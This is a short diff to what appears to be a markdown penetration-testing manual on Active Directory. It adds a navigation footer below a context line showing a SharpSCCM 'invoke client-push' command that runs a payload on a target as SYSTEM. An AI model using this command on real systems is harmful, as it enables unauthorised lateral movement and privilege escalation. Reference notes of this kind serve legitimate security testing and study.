@@ -126,3 +126,8 @@
 > > ```bash
 > > SharpSCCM.exe invoke client-push -t 10.10.10.20     # Trigger SCCM client push to run payload on target as SYSTEM
 > > ```
+
+---
+> [!INFO] 🗂️ Navigation
+> Section hub → [[🗂️ AD_HUB]]  ·  Manual home → [[README]]
+
